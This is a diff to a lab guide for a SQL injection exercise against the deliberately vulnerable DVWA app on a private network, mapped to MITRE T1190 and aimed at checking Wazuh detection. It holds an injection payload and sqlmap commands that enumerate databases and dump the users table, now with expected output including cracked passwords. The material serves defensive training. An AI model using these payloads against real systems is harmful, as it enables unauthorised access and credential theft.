@@ -1,6 +1,6 @@
 # Scenario 02: SQL Injection against DVWA
 
-**MITRE ATT&CK technique:** T1190 — Exploit Public-Facing Application
+**MITRE ATT&CK technique:** T1190 - Exploit Public-Facing Application
 **Target:** DVWA (Damn Vulnerable Web App), security level: low
 **Difficulty:** beginner/intermediate
 
@@ -14,12 +14,12 @@ ansible-playbook -i inventory.ini ../../ansible/wazuh-agent.yml \
 ```
 
 Visit `http://192.168.56.21` in Kali's browser, log in
-(`admin` / `password` — DVWA's documented default), set security level to
+(`admin` / `password` - DVWA's documented default), set security level to
 **low** under DVWA Security, then go to the SQL Injection module.
 
 ## Attack walkthrough (from Kali)
 
-1. **Manual confirmation** — in the SQLi input field, try:
+1. **Manual confirmation** - in the SQLi input field, try:
    ```
    1' OR '1'='1
    ```
@@ -39,6 +39,12 @@ Visit `http://192.168.56.21` in Kali's browser, log in
      --cookie="PHPSESSID=${PHPSESSID}; security=low" \
      --batch --dbs
    ```
+   **Expected output:**
+   ```text
+   available databases [2]:
+   [*] dvwa
+   [*] information_schema
+   ```
 
 3. **Dump a table** once you've identified the database:
    ```bash
@@ -46,6 +52,8 @@ Visit `http://192.168.56.21` in Kali's browser, log in
      --cookie="PHPSESSID=${PHPSESSID}; security=low" \
      --batch -D dvwa -T users --dump
    ```
+   **Expected output:**
+   5 rows dumped from `dvwa.users` (`admin`, `gordonb`, `1337`, `pablo`, `smithy`) with cracked MD5 passwords.
 
 ## What Wazuh should show
 
@@ -65,7 +73,7 @@ Visit `http://192.168.56.21` in Kali's browser, log in
   severity (level 12+)**, install `wazuh-rules/sqli-high-severity.xml`
   (rules **100300** level 12 and **100301** level 13) on `wazuh-manager`.
 - If nothing fires: this usually means the access log isn't being
-  shipped yet, not that the attack failed — check `ossec.conf` on the
+  shipped yet, not that the attack failed - check `ossec.conf` on the
   target first. This is a common and useful early lesson in log source
   coverage gaps.
 
